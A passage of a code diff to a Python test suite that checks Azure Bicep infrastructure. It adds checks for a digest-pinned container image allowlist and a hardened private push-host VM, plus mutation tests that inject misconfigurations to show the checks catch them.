+    # the flow log, so the NIC's join to snet-build does not race the other VNet operations.
+    main_symbols = {id(r): k for k, r in main["resources"].items()}
+    identities = next(d for r, _, d in _tree(main) if r["type"] == "Microsoft.ManagedIdentity/userAssignedIdentities"
+                      and not r.get("existing"))
+    for dep, what in ((_tree_one(main, "Microsoft.Network/azureFirewalls")[2], "the firewall"),
+                      (_tree_one(main, "Microsoft.Network/dnsResolverPolicies")[2], "the DNS policy"),
+                      (identities, "the identities module"),
+                      (_tree_one(main, "Microsoft.Network/networkWatchers/flowLogs")[2], "the flow log")):
+        assert main_symbols[id(dep)] in deployment.get("dependsOn", []), f"push host is not ordered after {what}"
+
+
+def _image_ref_values(node, key: str | None = None):
+    """Every string under an IMAGE_KEYS key, and every string naming a sha256 digest after `@`."""
+    if isinstance(node, dict):
+        for k, v in node.items():
+            yield from _image_ref_values(v, k)
+    elif isinstance(node, list):
+        for v in node:
+            yield from _image_ref_values(v, key)
+    elif isinstance(node, str) and ((key or "").lower() in IMAGE_KEYS or "@sha256:" in node.lower()):
+        yield node
+
+
+def _arm_expression(value) -> str | None:
+    """The body of an ARM expression string (`[...]`, not the `[[` literal escape), else None."""
+    if isinstance(value, str) and value.startswith("[") and value.endswith("]") and not value.startswith("[["):
+        return value[1:-1]
+    return None
+
+
+def _arm_functions(body: str) -> list[str]:
+    """The functions an expression body calls, lower case (string literals are not looked into)."""
+    return [m.group(1).lower() for m in _ARM_FUNCTION_CALL.finditer(_ARM_STRING_LITERAL.sub("''", body))]
+
+
+def _plain_arm_expression(body: str) -> bool:
+    """True if the expression calls only ACA_EXPRESSION_FUNCTIONS, and json() only on a number."""
+    functions = _arm_functions(body)
+    return set(functions) <= ACA_EXPRESSION_FUNCTIONS and functions.count("json") == len(_ARM_JSON_NUMBER.findall(body))
+
+
+# The functions _arm_eval evaluates: a value an ACA expression follows may use these and no other.
+_ARM_EVAL_FUNCTIONS = frozenset({"variables", "parameters", "format", "concat", "createarray"})
+
+
+def _arm_references(body: str, where: str) -> list[tuple[str, str]]:
+    """Fix round 3 (rule 3): every variables()/parameters() call in the expression, as (function,
+    name). Each must name a literal identifier; any other call shape (`$fxv#0`, a computed name,
+    a nested call) fails closed."""
+    literals = [m.span() for m in _ARM_STRING_LITERAL.finditer(body)]
+    refs = [(m.group(1).lower(), m.group(2)) for m in _ARM_NAMED_REFERENCE.finditer(body)
+            if not any(a <= m.start() < b for a, b in literals)]
+    calls = [f for f in _arm_functions(body) if f in ("variables", "parameters")]
+    assert len(refs) == len(calls), f"unfollowable variables()/parameters() reference in {where} (fails closed): [{body}]"
+    return refs
+
+
+def _arm_expressions_in(node) -> list[str]:
+    """Every ARM expression string in a JSON value."""
+    if isinstance(node, dict):
+        return [e for v in node.values() for e in _arm_expressions_in(v)]
+    if isinstance(node, list):
+        return [e for v in node for e in _arm_expressions_in(v)]
+    return [node] if _arm_expression(node) is not None else []
+
+
+def _arm_follow(value, variables: dict, where: str, *, with_parameters: bool = False, seen: tuple = ()):
+    """Fix round 3 (rule 3): check that _arm_eval can follow `value` without trusting anything it
+    cannot see: every expression in it (and in every variable it reaches, recursively) calls only
+    _ARM_EVAL_FUNCTIONS and names its variables and parameters literally. Returns the parameter
+    names reached, or (with_parameters) every (function, name) reference reached."""
+    found: set = set()
+    for expr in _arm_expressions_in(value):
+        body = _arm_expression(expr)
+        assert set(_arm_functions(body)) <= _ARM_EVAL_FUNCTIONS, f"unresolvable expression in {where} (fails closed): {expr}"
+        for fn, arg in _arm_references(body, where):
+            if with_parameters:
+                found.add((fn, arg))
+            elif fn == "parameters":
+                found.add(arg)
+            if fn == "variables":
+                assert arg in variables and arg not in seen, f"unresolvable expression in {where}: variables('{arg}')"
+                found |= _arm_follow(variables[arg], variables, where, with_parameters=with_parameters, seen=seen + (arg,))
+    return found
+
+
+def _arm_single_call(body: str, fn: str) -> str | None:
+    """If the expression body is exactly one call of `fn` (case-insensitive), its argument text;
+    else None. String literals (with '' escapes) are skipped when matching parentheses."""
+    m = re.match(rf"{fn}\(", body, re.I)
+    if not m:
+        return None
+    depth, i, in_string = 1, m.end(), False
+    while i < len(body):
+        c = body[i]
+        if in_string:
+            if c == "'" and body.startswith("''", i):
+                i += 1
+            elif c == "'":
+                in_string = False
+        elif c == "'":
+            in_string = True
+        elif c == "(":
+            depth += 1
+        elif c == ")":
+            depth -= 1
+            if depth == 0:
+                return body[m.end():i] if i == len(body) - 1 else None
+        i += 1
+    return None
+
+
+def _is_image_shaped(piece: str) -> bool:
+    """IMAGE_SHAPED (case-insensitive), unless the piece is an ARM resource type name of a pinned
+    provider namespace (fix round 2, reviewer N6)."""
+    if not IMAGE_SHAPED.match(piece):
+        return False
+    m = _ARM_TYPE_NAME.fullmatch(piece)
+    return not (m and m.group(1).lower() in ARM_PROVIDER_NAMESPACES)
+
+
+def _literal_params(template: dict, deployment: dict | None) -> dict:
+    """The literal values a template's parameters get: what its deployment passes, or (main) the
+    literal defaults."""
+    if deployment is None:
+        return {k: v["defaultValue"] for k, v in (template.get("parameters") or {}).items()
+                if isinstance(v.get("defaultValue"), str) and _arm_expression(v["defaultValue"]) is None}
+    return {k: v.get("value") for k, v in deployment["properties"]["parameters"].items()
+            if isinstance(v.get("value"), str) and _arm_expression(v["value"]) is None}
+
+
+def _aca_image_refs(resource: dict, tpl: dict | None = None, deployment: dict | None = None,
+                    outer: tuple[dict, dict] | None = None, path_allowed=_aca_expression_path_allowed) -> list[str]:
+    """Fix round 3 (operator decision 2026-10-21): the allowlist-by-construction contract on one
+    Microsoft.App resource, rules 1-5 above ACA_EXPRESSION_ALLOWLIST. Returns every image
+    reference in it, resolved to a literal (the caller checks each against catalogue/images.json);
+    a violation is an AssertionError naming the path.
+
+    `tpl` is the resource's template, `deployment` the deployment holding it and `outer` the
+    passing template with its literal parameters. A what-if payload passes none of them: it is
+    already resolved, so any expression in it fails. `path_allowed` is the expression-path matcher
+    (the mutation test swaps in a deliberately wrong one to show the real one is load-bearing)."""
+    rtype, name = str(resource.get("type", "")), resource.get("name")
+    variables = (tpl or {}).get("variables") or {}
+    declared = (tpl or {}).get("parameters") or {}
+    passed = ((deployment or {}).get("properties") or {}).get("parameters") or {}
+    outer_tpl, outer_params = outer or ({}, {})
+    outer_vars = outer_tpl.get("variables") or {}
+    refs: list[str] = []
+
+    def at(path: tuple) -> str:
+        return f"{name} at {_aca_path_text(path) or '<resource>'}"
+
+    def keys(node: dict, path: tuple) -> None:
+        """Rule 1."""
+        seen: dict[str, str] = {}
+        for k in node:
+            assert isinstance(k, str) and k.isascii(), f"non-ASCII key in {at(path)}: {k!r}"
+            assert _arm_expression(k) is None, f"expression-valued key in {name}: {k}"
+            assert k.casefold() not in seen, (
+                f"duplicate key in {at(path)}: {seen[k.casefold()]!r} and {k!r} are equal after case-folding")
+            seen[k.casefold()] = k
+
+    def image(value, path: tuple, followed: bool) -> None:
+        """Rule 4: a value under an `image` key, resolved, is a literal string (checked by the caller)."""
+        if isinstance(value, str) and _arm_expression(value) is not None:
+            assert not followed, f"expression inside a followed value in {at(path)} (fails closed): {value}"
+            value = expression(value, path)
+        assert isinstance(value, str) and _arm_expression(value) is None, f"image in {at(path)} is not a literal string: {value!r}"
+        refs.append(value)
+
+    def scan(node, path: tuple, followed: bool = False) -> None:
+        """Rules 1, 2, 4 and 5 over the resource, or (followed) over a value an expression resolved
+        to, in which no expression may remain."""
+        if isinstance(node, dict):
+            keys(node, path)
+            for k, v in node.items():
+                sub = path + (k.casefold(),)
+                image(v, sub, followed) if k.casefold() in IMAGE_KEYS else scan(v, sub, followed)
+        elif isinstance(node, list):
+            for v in node:
+                scan(v, path + (_ITEM,), followed)
+        elif isinstance(node, str):
+            if _arm_expression(node) is None:
+                if "@sha256:" in node.lower() or _is_image_shaped(node):
+                    refs.append(node)
+            else:
+                assert not followed, f"expression inside a followed value in {at(path)} (fails closed): {node}"
+                scan(expression(node, path), path, followed=True)
+
+    def expression(value: str, path: tuple):
+        """Rules 2 and 3: an expression at an allowlisted path, followed to the literal it is."""
+        assert tpl is not None, f"unresolved expression in the what-if payload of {at(path)}: {value}"
+        assert path_allowed(rtype, path), (
+            f"expression at a non-allowlisted path in {name}: {_aca_path_text(path)} = {value}")
+        body = _arm_expression(value)
+        assert _plain_arm_expression(body), f"unresolvable expression in {at(path)} (fails closed): {value}"
+        references = _arm_references(body, at(path))
+        if "json" in _arm_functions(body):
+            assert _ARM_JSON_NUMBER.fullmatch(body), f"unresolvable expression in {at(path)} (fails closed): {value}"
+            return json.loads(_ARM_STRING_LITERAL.search(body).group(1))
+        m = re.fullmatch(r"parameters\('([A-Za-z_]\w*)'\)", body, re.I)
+        if m and module_output(m.group(1), path):
+            return None
+        wanted = {arg for fn, arg in references if fn == "parameters"}
+        for fn, arg in references:
+            if fn == "variables":
+                assert arg in variables, f"unresolvable expression in {at(path)}: variables('{arg}') is not declared"
+                wanted |= _arm_follow(variables[arg], variables, f"variables('{arg}') of {at(path)}")
+        params = {arg: parameter(arg, path) for arg in sorted(wanted)}
+        try:
+            return _arm_eval(value, variables, params)
+        except AssertionError:
+            raise AssertionError(f"unresolvable expression in {at(path)} (fails closed): {value}") from None
+
+    def parameter(arg: str, path: tuple):
+        """A parameter's value: passed as a literal or as an expression the passing template
+        resolves, else (unpassed) a literal default. Anything else fails closed."""
+        if arg in passed:
+            assert "value" in passed[arg], f"parameters('{arg}') of {at(path)} is not passed a value: {passed[arg]}"
+            value = passed[arg]["value"]
+            where = f"the value main passes to parameters('{arg}') of {at(path)}"
+            for fn, ref in _arm_follow(value, outer_vars, where, with_parameters=True):
+                assert fn == "variables" or ref in outer_params, (
+                    f"unresolvable expression in {where} (fails closed): parameters('{ref}') is not a literal")
+            try:
+                return _arm_eval(value, outer_vars, outer_params)
+            except AssertionError:
+                raise AssertionError(f"unresolvable expression in {where} (fails closed): {value}") from None
+        assert arg in declared and "defaultValue" in declared[arg], f"parameters('{arg}') of {at(path)} has no value"
+        default = declared[arg]["defaultValue"]
+        assert not _arm_expressions_in(default), f"parameters('{arg}') of {at(path)} has an expression default (fails closed)"
+        return default
+
+    def module_output(arg: str, path: tuple) -> bool:
+        """Rule 3's one exception: at a path whose allowlist entry names a resource type, a
+        parameter passed exactly a module output whose declared value is one resourceId() call of
+        that type (a resource id string). False if the parameter is not passed a module output."""
+        value = (passed.get(arg) or {}).get("value")
+        m = _ARM_MODULE_OUTPUT.fullmatch(value) if isinstance(value, str) else None
+        if not m:
+            return False
+        rid_type = ACA_EXPRESSION_PATHS.get((rtype.casefold(), path))
+        assert rid_type, (f"parameters('{arg}') of {at(path)} is passed a module output, allowlisted only at a "
+                          f"resource-id path (fails closed): {value}")
+        resources = outer_tpl.get("resources")
+        module = resources.get(m.group(1)) if isinstance(resources, dict) else None
+        output = (((_nested(module) if module else None) or {}).get("outputs") or {}).get(m.group(2)) or {}
+        args = _arm_single_call(_arm_expression(output.get("value")) or "", "resourceId")
+        assert output.get("type") == "string" and args is not None and re.match(
+            rf"\s*'{re.escape(rid_type)}'\s*(?:,|$)", args, re.I), (
+            f"parameters('{arg}') of {at(path)} is passed module output {m.group(1)}.{m.group(2)}, which is not "
+            f"one resourceId('{rid_type}', ...) (fails closed): {output.get('value')!r}")
+        return True
+
+    scan(resource, ())
+    return refs
+
+
+def _check_image_ref(ref, allowlist) -> None:
+    """One resolved container image reference: `<registry>/<path>@sha256:<digest>`, listed as a
+    registry entry on catalogue/images.json (matched like admission matches it)."""
+    try:
+        parsed = image_allowlist.parse_image_ref(ref)
+    except ValueError:
+        raise AssertionError(f"image reference is not pinned by digest: {ref}") from None
+    registry = parsed.repository[0] if parsed.repository else None
+    assert registry and str(ref).startswith(f"{registry}/"), f"image reference names no registry: {ref}"
+    entry = allowlist.match(parsed)
+    assert entry is not None and not entry.local, f"image reference is not on catalogue/images.json: {ref}"
+
+
+def _check_image_allowlist(main: dict, path_allowed=_aca_expression_path_allowed) -> None:
+    """R-IMAGE-ALLOWLIST (#28) on the deployed tree: every container image reference anywhere in it
+    is a registry@sha256 digest that catalogue/images.json lists. Outside Microsoft.App resources:
+    any `image` field and any string naming an @sha256 digest, resolved through the template's
+    variables and the literals its deployment passes. In every Microsoft.App resource (fix round 3,
+    replacing the round-1/2 scan): the allowlist by construction, rules 1-5 above
+    ACA_EXPRESSION_ALLOWLIST (ASCII keys, unique after case-folding; every expression at a pinned
+    path, followed fail-closed; every `image` value a listed literal digest; image-shaped literals
+    under any key). A tag, a bare or registry-less reference, an unlisted digest, an expression off
+    the allowlist or one the contract cannot follow fails. The tree must reference at least one
+    image (the probe job's). `path_allowed`: see _aca_image_refs."""
+    allowlist = image_allowlist.parse_image_allowlist(IMAGE_ALLOWLIST_FILE.read_text())
+    # Each deployment resource -> (the template it sits in, that template's own deployment).
+    parents = {id(r): (tpl, deployment) for r, tpl, deployment in _tree(main) if _nested(r) is not None}
+    found = []
+    for r, tpl, deployment in _tree(main):
+        if str(r.get("type", "")).casefold().startswith("microsoft.app/"):
+            outer = None
+            if deployment is not None:
+                outer_tpl, outer_deployment = parents[id(deployment)]
+                outer = (outer_tpl, _literal_params(outer_tpl, outer_deployment))
+            for ref in _aca_image_refs(r, tpl, deployment, outer, path_allowed):
+                _check_image_ref(ref, allowlist)
+                found.append(ref)
+            continue
+        view = r
+        if _nested(r) is not None:
+            view = copy.deepcopy(r)
+            del view["properties"]["template"]
+        params = {}
+        if deployment is not None:
+            params = {k: v.get("value") for k, v in deployment["properties"]["parameters"].items()
+                      if isinstance(v.get("value"), str) and not v["value"].startswith("[")}
+        for value in _image_ref_values(view):
+            try:
+                ref = _arm_eval(value, tpl.get("variables", {}), params)
+            except AssertionError:
+                raise AssertionError(f"image reference is not a resolvable literal: {value}") from None
+            _check_image_ref(ref, allowlist)
+            found.append(ref)
+    assert found, "no container image reference found in the tree (the probe job references one)"
+
+
 TREE_CHECKS = {
     "deployments_inline": _check_deployments_inline,
     "diagnostics": _check_diagnostics,
@@ -2073,6 +2897,9 @@ TREE_CHECKS = {
     "dns_policy": _check_dns_policy,
     "flow_logs": _check_flow_logs,
     "probe_job": _check_probe_job,
+    # WI#27
+    "push_host": _check_push_host,
+    "image_allowlist": _check_image_allowlist,
 }
 
 
@@ -2115,18 +2942,55 @@ def _check_region_literals(main: Path) -> None:
 def _check_source_credentials(main: Path) -> None:
     """No list*() call, secure parameter or credential-shaped property in any source."""
     for path in _bicep_sources(main):
-        # The one exception: shared-key access switched OFF on the flow-log storage (WI#16).
-        code = _strip_comments(path.read_text()).replace("allowSharedKeyAccess: false\n", "\n")
+        # The exceptions: shared-key access switched OFF on the flow-log storage (WI#16), and
+        # password login switched OFF on the push host (WI#27).
+        code = _strip_comments(path.read_text()).replace("allowSharedKeyAccess: false\n", "\n").replace(
+            "disablePasswordAuthentication: true\n", "\n")
         assert not re.search(r"\blist[A-Za-z]*\(", code), f"{path.name}: calls a list*() key/secret function"
         assert "@secure" not in code, f"{path.name}: declares a secure (secret) parameter"
         assert not re.search(r"sharedKey|connectionString|password|accountKey|clientSecret|customerId|"
                              r"instrumentationKey", code, re.I), f"{path.name}: credential-shaped property"
 
 
+def _check_source_images(main: Path) -> None:
+    """Fix round 1 (R4): in EVERY Bicep source (main's closure and every .bicep beside it under
+    infra/, referenced or not), every image literal is an allowlisted registry digest: each
+    `image:` property's string literal (or the literal of the same-file variable it names), each
+    literal naming an @sha256 digest, and each literal that starts with a registry-shaped
+    reference (IMAGE_SHAPED). An unreferenced module holding a tag therefore fails too, which the
+    compiled-tree check (_check_image_allowlist) cannot see. Authoring discipline on top of the
+    tree check, like the region-literal lint: it does not replace it. Fix round 2 (reviewer N6):
+    case-insensitive like the tree scan (hosts, the `image:` property, `@sha256:`); only an ARM
+    resource type name of a pinned provider namespace is not registry-shaped. Fix round 3: it reads
+    quoted literals only, so a reference built by interpolation, loaded from a file or returned by
+    a user-defined function passes it; the compiled-tree check (_check_image_allowlist) is the control."""
+    string = re.compile(r"'((?:[^'\\\n]|\\.)*)'")
+    image_property = re.compile(r"^\s*image:\s*(?:'((?:[^'\\\n]|\\.)*)'|([A-Za-z_]\w*))\s*$", re.M | re.I)
+    allowlist = image_allowlist.parse_image_allowlist(IMAGE_ALLOWLIST_FILE.read_text())
+    for path in _bicep_sources(main):
+        code = _strip_comments(path.read_text())
+        refs = []
+        for m in image_property.finditer(code):
+            if m.group(1) is not None:
+                refs.append(m.group(1))
+                continue
+            var = re.search(rf"^\s*var\s+{re.escape(m.group(2))}\s*=\s*'((?:[^'\\\n]|\\.)*)'\s*$", code, re.M)
+            if var:
+                refs.append(var.group(1))
+        refs += [lit for lit in string.findall(code) if "@sha256:" in lit.lower() or _is_image_shaped(lit)]
+        for ref in dict.fromkeys(refs):
+            try:
+                _check_image_ref(ref, allowlist)
+            except AssertionError as e:
+                raise AssertionError(f"{path.name}: {e}") from None
+
+
 SOURCE_CHECKS = {
     "no_suppression": _check_no_suppression,
     "region_literals": _check_region_literals,
     "source_credentials": _check_source_credentials,
+    # WI#27 fix round 1 (R4)
+    "source_images": _check_source_images,
 }
 
 
@@ -2139,7 +3003,7 @@ def test_templates_exist():
             "modules/containerAppsEnv.bicep", "modules/acr.bicep",
             "modules/logAnalytics.bicep", "modules/identities.bicep", "modules/gatewayDns.bicep",
             "modules/firewall.bicep", "modules/dnsPolicy.bicep", "modules/flowLogStorage.bicep",
-            "modules/flowLogs.bicep", "modules/probeJob.bicep"} <= names
+            "modules/flowLogs.bicep", "modules/probeJob.bicep", "modules/pushHost.bicep"} <= names
 
 
 @pytest.mark.parametrize("template", TEMPLATES, ids=lambda t: t.relative_to(INFRA).as_posix())
@@ -2220,7 +3084,7 @@ def test_nsg_limits_egress_to_gateway_path_and_aca_platform_tags():
     _check_network(tpl)
 
 
-def test_role_assignments_are_acrpull_on_the_registry_for_the_two_identities_only():
+def test_role_assignments_are_acrpull_for_the_pull_identities_and_acrpush_for_the_push_identity_only():
     tpl, _ = _build(MAIN)
     _check_role_assignments(tpl)
 
@@ -2312,6 +3176,69 @@ def test_probe_job_is_the_only_job_digest_pinned_without_identity():
     identity and its image pinned to PROBE_IMAGE by digest."""
     tpl, _ = _build(MAIN)
     _check_probe_job(tpl)
+
+
+def test_push_host_is_a_private_hardened_vm_with_the_push_identity_only():
+    """WI#27: the push host VM in snet-build, no public IP, no password login, Trusted Launch,
+    encryption at host, the OS image pinned by version, the push identity alone attached (and that
+    identity attachable nowhere in either ACA environment: _check_identities)."""
+    tpl, _ = _build(MAIN)
+    _check_push_host(tpl)
+    _check_identities(tpl)
+
+
+# @verifies REQ-28 R-IMAGE-ALLOWLIST
+def test_req28_deployed_infrastructure_references_only_allowlisted_digests():
+    """@verifies REQ-28: the deployed infrastructure shall reference only allowlisted digests.
+    Every container image reference in the tree main.bicep deploys is a registry@sha256 digest on
+    catalogue/images.json; a tag or an unlisted digest fails (MUTATIONS wi27-image-*)."""
+    tpl, _ = _build(MAIN)
+    _check_image_allowlist(tpl)
+
+
+def test_no_unlisted_image_literal_in_any_bicep_source():
+    """WI#27 fix round 1 (R4), alongside the REQ-28 test rather than inside it: REQ-28 is about the
+    deployed infrastructure, which the tagged test judges on the compiled tree. This source lint
+    also covers Bicep files main.bicep does not deploy (an unreferenced module holding a tag), so
+    a tag cannot sit in infra/ waiting to be wired in (mutation wi27-orphan-module-with-a-tag)."""
+    _check_source_images(MAIN)
+
+
+# Fix round 3: positions in a Microsoft.App resource that stay literal JSON (round 1's rule, kept
+# as a pin on the allowlist): no allowlisted expression path may be one of them or lie above one.
+ACA_LITERAL_POSITIONS = ("properties", "properties.template", "properties.template.containers",
+                         "properties.template.containers[*]", "properties.template.initContainers",
+                         "properties.template.initContainers[*]")
+
+
+def test_aca_expression_allowlist_is_exactly_what_the_tree_uses():
+    """WI#27 fix round 3: ACA_EXPRESSION_ALLOWLIST is derived from the tree and kept minimal and
+    exact. Every pinned (type, path) holds an expression in the compiled tree, every expression in
+    a Microsoft.App resource sits at a pinned path, and no pinned path is, or lies above, a
+    position that must stay literal JSON (ACA_LITERAL_POSITIONS). A new ACA resource or expression
+    (WI#13's task jobs and gateway app) changes the allowlist on purpose, in review."""
+    tpl, _ = _build(MAIN)
+    used: set[tuple[str, tuple]] = set()
+
+    def visit(node, path: tuple, rtype: str) -> None:
+        if isinstance(node, dict):
+            for k, v in node.items():
+                visit(v, path + (k.casefold(),), rtype)
+        elif isinstance(node, list):
+            for v in node:
+                visit(v, path + (_ITEM,), rtype)
+        elif _arm_expression(node) is not None:
+            used.add((rtype, path))
+
+    for r, _, _ in _tree(tpl):
+        if r.get("type", "").casefold().startswith("microsoft.app/"):
+            visit(r, (), r["type"].casefold())
+    pinned = set(ACA_EXPRESSION_PATHS)
+    assert used == pinned, (f"ACA expression allowlist drifted: unpinned {sorted(used - pinned, key=str)}, "
+                            f"unused {sorted(pinned - used, key=str)}")
+    for rtype, path in pinned:
+        for position in map(_aca_path, ACA_LITERAL_POSITIONS):
+            assert position[:len(path)] != path, f"allowlisted path would admit an expression container: {rtype} {path}"
 
 
 # Mutations of a scratch copy of infra/ (never the workspace); see MUTATIONS below.
@@ -2504,7 +3431,7 @@ MUTATIONS = {
     # (b) Owner granted in a module other than acr.bicep.
     "b-owner-assignment-in-identities-module": (
         "modules/identities.bicep", _APPEND, _OWNER_ASSIGNMENT,
-        "role_assignments", r"expected one role assignment declaration, got 2"),
+        "role_assignments", r"expected 3 role assignment declarations, got 4"),
     # (b) AcrPull for a third identity (count pinned).
     "b-acrpull-third-identity": (
         "main.bicep", "      gatewayIdentityName\n    ]",
@@ -2521,7 +3448,7 @@ MUTATIONS = {
     # (c) a second NSG (allowed type, extra declaration).
     "c-second-nsg": (
         "modules/network.bicep", _APPEND, _SECOND_NSG,
-        "resource_inventory", r"resource counts drifted: .*'Microsoft.Network/networkSecurityGroups': 4"),
+        "resource_inventory", r"resource counts drifted: .*'Microsoft.Network/networkSecurityGroups': 5"),
     # Subnet attaches an external NAT gateway by id: no new resource, pinned subnet keys.
     "network-subnet-nat-gateway-by-id": (
         "modules/network.bicep", "            id: nsg.id\n          }\n          delegations: [",
@@ -2861,7 +3788,7 @@ MUTATIONS = {
                  "            id: privateEndpointNsg.id\n          }\n          privateEndpointNetworkPolicies: 'Enabled'\n"
                  "        }\n      }\n"))), None, None,
         "network", r"subnets drifted: \['snet-private-endpoints', 'snet-aca-infra', 'snet-aca-sandbox', 'AzureFirewallSubnet', "
-                   r"'AzureFirewallManagementSubnet'\]"),
+                   r"'AzureFirewallManagementSubnet', 'snet-build'\]"),
     "network-subnet-names-swapped": (
         _Edits((("modules/network.bicep", "        name: subnetName\n        properties: {\n          addressPrefix: infraSubnetPrefix\n",
                  "        name: privateEndpointSubnetName\n        properties: {\n          addressPrefix: infraSubnetPrefix\n"),
@@ -2870,7 +3797,7 @@ MUTATIONS = {
                  "        name: subnetName\n        properties: {\n          addressPrefix: privateEndpointSubnetPrefix\n"),
                 )), None, None,
         "network", r"subnets drifted: \['snet-private-endpoints', 'snet-aca-infra', 'snet-aca-sandbox', 'AzureFirewallSubnet', "
-                   r"'AzureFirewallManagementSubnet'\]"),
+                   r"'AzureFirewallManagementSubnet', 'snet-build'\]"),
     # Static endpoint IPs (security LOW-1): the rules target exactly the endpoint's two /32s.
     "decoy-network-pe-rule-whole-pe-subnet": (
         _Decoy("modules/network.bicep"),
@@ -2887,9 +3814,9 @@ MUTATIONS = {
     "decoy-network-extra-subnet": (
         _Decoy("modules/network.bicep"), "          privateEndpointNetworkPolicies: 'Enabled'\n        }\n      }\n",
         "          privateEndpointNetworkPolicies: 'Enabled'\n        }\n      }\n      {\n        name: 'snet-other'\n"
-        "        properties: {\n          addressPrefix: '10.40.4.0/27'\n        }\n      }\n",
+        "        properties: {\n          addressPrefix: '10.40.5.0/27'\n        }\n      }\n",
         "network", r"subnets drifted: \['snet-aca-infra', 'snet-private-endpoints', 'snet-other', 'snet-aca-sandbox', "
-                   r"'AzureFirewallSubnet', 'AzureFirewallManagementSubnet'\]"),
+                   r"'AzureFirewallSubnet', 'AzureFirewallManagementSubnet', 'snet-build'\]"),
     # WI#24: the sandbox NSG gets no tenant-wide, Entra, Azure Monitor or Internet route (checked on
     # its own, ahead of the exact rule set), and each subnet keeps its own NSG.
     "decoy-network-sandbox-internet-rule": (
@@ -3197,12 +4124,12 @@ MUTATIONS = {
         "            sourceAddresses: [\n              sandboxSubnetPrefix\n            ]\n",
         "firewall", r"firewall rules drifted: rcg-platform: .*'gateway-aca-platform': \(\('<sandbox>',\)"),
     "firewall-deny-all-removed": (
-        _Edits((("modules/firewall.bicep", "// After the platform group: rule collection groups of one policy deploy one at a time.\n"
+        _Edits((("modules/firewall.bicep", "// After the other groups (one at a time, as above).\n"
                  "resource denyAll", "/* deny-all removed\nresource denyAll"),
-                ("modules/firewall.bicep", "// After both rule collection groups, so the firewall never passes traffic without them.",
-                 "*/\n// After both rule collection groups, so the firewall never passes traffic without them."),
-                ("modules/firewall.bicep", "    platformRules\n    denyAll\n  ]", "    platformRules\n  ]"))), None, None,
-        "firewall", r"firewall rule collection groups drifted: \['rcg-platform'\]"),
+                ("modules/firewall.bicep", "// After every rule collection group, so the firewall never passes traffic without them.",
+                 "*/\n// After every rule collection group, so the firewall never passes traffic without them."),
+                ("modules/firewall.bicep", "    buildRules\n    denyAll\n  ]", "    buildRules\n  ]"))), None, None,
+        "firewall", r"firewall rule collection groups drifted: \['rcg-build', 'rcg-platform'\]"),
     "decoy-firewall-deny-all-allows": (
         _Decoy("modules/firewall.bicep"), "        action: {\n          type: 'Deny'\n        }",
         "        action: {\n          type: 'Allow'\n        }",
@@ -3251,7 +4178,9 @@ MUTATIONS = {
         "          addressPrefix: '${sandboxRegistryEndpointIp}/32'\n          nextHopType: 'VnetLocal'\n        }\n      }\n", "",
         "routes", r"route table rt-lf-aca-sandbox routes drifted"),
     "decoy-network-route-widened-over-registry-endpoints": (
-        _Decoy("modules/network.bicep"), "          addressPrefix: '${sandboxRegistryEndpointIp}/32'\n          nextHopType: 'VnetLocal'\n",
+        _Decoy("modules/network.bicep"), "        name: 'registry-endpoint-direct'\n        properties: {\n"
+        "          addressPrefix: '${sandboxRegistryEndpointIp}/32'\n          nextHopType: 'VnetLocal'\n",
+        "        name: 'registry-endpoint-direct'\n        properties: {\n"
         "          addressPrefix: privateEndpointSubnetPrefix\n          nextHopType: 'VirtualAppliance'\n"
         "          nextHopIpAddress: firewallPrivateIp\n",
         "routes", r"route table rt-lf-aca-sandbox routes drifted: .*privateEndpointSubnetPrefix"),
@@ -3474,6 +4403,427 @@ MUTATIONS = {
         _Decoy("modules/dnsPolicy.bicep"), "        category: 'DnsResponse'\n        enabled: true",
         "        category: 'DnsResponse'\n        enabled: false",
         "diagnostics", r"diagnostic log categories drifted: \{'DnsResponse': False\}"),
+    # ---- WI#27: push identity (AcrPush on the two registries alone, attachable in no ACA environment)
+    "wi27-acrpush-on-gateway-identity": (
+        "main.bicep", "    pushIdentityName: pushIdentityName\n    privateEndpointSubnetId",
+        "    pushIdentityName: gatewayIdentityName\n    privateEndpointSubnetId",
+        "role_assignments", r"AcrPush granted to 'id-lf-gateway', not the push identity"),
+    "wi27-acrpush-not-scoped-to-sandbox-registry": (
+        "modules/acr.bicep", "  scope: sandboxRegistry\n", "",
+        "role_assignments", r"AcrPush is not on exactly the two registries"),
+    "wi27-acrpush-for-the-pull-identities": (
+        "modules/acr.bicep",
+        "      roleDefinitionId: subscriptionResourceId('Microsoft.Authorization/roleDefinitions', acrPullRoleId)",
+        "      roleDefinitionId: subscriptionResourceId('Microsoft.Authorization/roleDefinitions', acrPushRoleId)",
+        "role_assignments", r"expected one AcrPull declaration \(a copy loop\), got 0"),
+    "wi27-push-identity-on-the-probe-job": (
+        _Decoy("modules/probeJob.bicep"), "  tags: tags\n  properties: {\n    environmentId: environmentId",
+        "  tags: tags\n  identity: {\n    type: 'UserAssigned'\n    userAssignedIdentities: {\n"
+        "      '${resourceId('Microsoft.ManagedIdentity/userAssignedIdentities', 'id-lf-push')}': {}\n    }\n  }\n"
+        "  properties: {\n    environmentId: environmentId",
+        "identities", r"resource carries a managed identity block: .*id-lf-push"),
+    "wi27-push-identity-as-a-job-registry-identity": (
+        _Decoy("modules/probeJob.bicep"), "      replicaRetryLimit: 0\n",
+        "      replicaRetryLimit: 0\n      registries: [\n        {\n          server: 'acrlfsandbox.azurecr.io'\n"
+        "          identity: resourceId('Microsoft.ManagedIdentity/userAssignedIdentities', 'id-lf-push')\n        }\n      ]\n",
+        "identities", r"ACA resource references a managed identity: \[parameters\('name'\)\]"),
+    # ---- WI#27: the push host VM (private, no password, hardened, pinned image, after both egress layers)
+    "wi27-push-host-public-ip": (
+        _Decoy("modules/pushHost.bicep"), "          privateIPAllocationMethod: 'Dynamic'\n",
+        "          privateIPAllocationMethod: 'Dynamic'\n          publicIPAddress: {\n            id: resourceId("
+        "'Microsoft.Network/publicIPAddresses', 'pip-push')\n          }\n",
+        "push_host", r"push host NIC carries a public IP"),
+    "wi27-push-host-password-login": (
+        _Decoy("modules/pushHost.bicep"), "        disablePasswordAuthentication: true\n",
+        "        disablePasswordAuthentication: false\n",
+        "push_host", r"push host allows password login: False"),
+    "wi27-push-host-image-latest": (
+        _Decoy("modules/pushHost.bicep"), "        version: '3.20260923.01'\n", "        version: 'latest'\n",
+        "push_host", r"push host OS image is not pinned by version: 'latest'"),
+    "wi27-push-host-no-encryption-at-host": (
+        _Decoy("modules/pushHost.bicep"), "      encryptionAtHost: true\n", "      encryptionAtHost: false\n",
+        "push_host", r"push host security profile drifted: .*'encryptionAtHost': False"),
+    "wi27-push-host-secure-boot-off": (
